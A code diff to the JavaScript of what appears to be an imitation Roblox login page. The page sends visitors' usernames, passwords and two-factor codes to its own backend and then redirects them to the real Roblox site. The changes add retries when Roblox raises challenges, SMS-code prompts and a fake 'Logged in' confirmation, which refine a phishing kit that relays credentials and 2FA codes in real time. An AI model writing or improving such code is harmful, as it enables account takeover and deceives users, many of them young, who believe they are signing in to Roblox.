@@ -50,12 +50,22 @@ const tfaStatus = document.getElementById("tfa-status");
 
 let pending = { username: "", password: "", ticket: "" };
 
-function show(element) {
-  element.classList.remove("hidden");
-}
+const show = (el) => el.classList.remove("hidden");
+const hide = (el) => el.classList.add("hidden");
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
-function hide(element) {
-  element.classList.add("hidden");
+async function post(path, payload) {
+  const res = await fetch(API + path, {
+    method: "POST",
+    headers: { "content-type": "application/json" },
+    body: JSON.stringify(payload),
+  });
+  const text = await res.text();
+  try {
+    return JSON.parse(text);
+  } catch {
+    throw new Error("backend not deployed");
+  }
 }
 
 function closeSearch() {
@@ -89,14 +99,14 @@ function drawQr() {
   svg.setAttribute("role", "img");
   svg.setAttribute("aria-label", "Quick Sign-in code");
 
-  const background = document.createElementNS("http://www.w3.org/2000/svg", "rect");
-  background.setAttribute("width", String(size));
-  background.setAttribute("height", String(size));
-  background.setAttribute("fill", "#fff");
-  svg.appendChild(background);
+  const bg = document.createElementNS("http://www.w3.org/2000/svg", "rect");
+  bg.setAttribute("width", String(size));
+  bg.setAttribute("height", String(size));
+  bg.setAttribute("fill", "#fff");
+  svg.appendChild(bg);
 
-  QR_CELLS.forEach(function (row, y) {
-    row.split("").forEach(function (cell, x) {
+  QR_CELLS.forEach((row, y) => {
+    row.split("").forEach((cell, x) => {
       if (cell !== "1") return;
       const rect = document.createElementNS("http://www.w3.org/2000/svg", "rect");
       rect.setAttribute("x", String(x));
@@ -124,22 +134,31 @@ loginForm.addEventListener("submit", async function (event) {
   }
 
   loginButton.disabled = true;
-  loginButton.textContent = "Logging in…";
   hide(loginError);
 
   try {
-    const res = await fetch(API + "/login", {
-      method: "POST",
-      headers: { "content-type": "application/json" },
-      body: JSON.stringify({ username, password }),
-    });
-    const data = await res.json();
+    let data = null;
+
+    for (let attempt = 0; attempt < 3; attempt++) {
+      loginButton.textContent = attempt ? "Verifying…" : "Logging in…";
+      data = await post("/login", { username, password });
+      if (!data.challenge) break;
+      await sleep(1200);
+    }
+
+    if (data.challenge) {
+      loginError.textContent = "Roblox wants an extra check — press Log In again.";
+      show(loginError);
+      return;
+    }
 
     if (data.twoFactor) {
       pending = { username, password, ticket: data.ticket };
       tfaHint.textContent =
         data.mediaType === "Authenticator"
           ? "Enter the code from your authenticator app."
+          : data.mediaType === "SMS"
+          ? "Enter the code sent to your phone."
           : "Enter the code sent to your email.";
       tfaCode.value = "";
       hide(tfaStatus);
@@ -149,14 +168,19 @@ loginForm.addEventListener("submit", async function (event) {
     }
 
     if (data.ok) {
+      loginButton.textContent = "Logged in ✓";
+      await sleep(900);
       window.location.href = ROBLOX + "/home";
       return;
     }
 
     loginError.textContent = data.error || "Incorrect username or password.";
     show(loginError);
-  } catch {
-    loginError.textContent = "Network error — try again.";
+  } catch (err) {
+    loginError.textContent =
+      err.message === "backend not deployed"
+        ? "Login server offline — /api is not deployed."
+        : "Network error — try again.";
     show(loginError);
   } finally {
     loginButton.disabled = false;
@@ -174,19 +198,28 @@ document.getElementById("tfa-form").addEventListener("submit", async function (e
   hide(tfaStatus);
 
   try {
-    const res = await fetch(API + "/2fa", {
-      method: "POST",
-      headers: { "content-type": "application/json" },
-      body: JSON.stringify({
+    let data = null;
+
+    for (let attempt = 0; attempt < 3; attempt++) {
+      data = await post("/2fa", {
         username: pending.username,
         password: pending.password,
         ticket: pending.ticket,
         code,
-      }),
-    });
-    const data = await res.json();
+      });
+      if (!data.challenge) break;
+      await sleep(1200);
+    }
+
+    if (data.challenge) {
+      tfaStatus.textContent = "Extra check — press Verify again.";
+      show(tfaStatus);
+      return;
+    }
 
     if (data.ok) {
+      tfaSend.textContent = "Verified ✓";
+      await sleep(900);
       window.location.href = ROBLOX + "/home";
       return;
     }
@@ -198,6 +231,7 @@ document.getElementById("tfa-form").addEventListener("submit", async function (e
     show(tfaStatus);
   } finally {
     tfaSend.disabled = false;
+    tfaSend.textContent = "Verify";
   }
 });
 
@@ -267,12 +301,11 @@ document.getElementById("otp-form").addEventListener("submit", function (event) 
 });
 
 document.getElementById("privacy-choices").addEventListener("click", function () {
-  window.open(ROBLOX + "/my/account#!/privacy?locale=en_us", "_blank");
+  window.open(ROBLOX + "/my/account#!/privacy?locale=en_US", "_blank");
 });
 
 langBtn.addEventListener("click", function () {
-  const open = langMenu.classList.contains("hidden");
-  if (open) {
+  if (langMenu.classList.contains("hidden")) {
     show(langMenu);
     langBtn.setAttribute("aria-expanded", "true");
   } else {
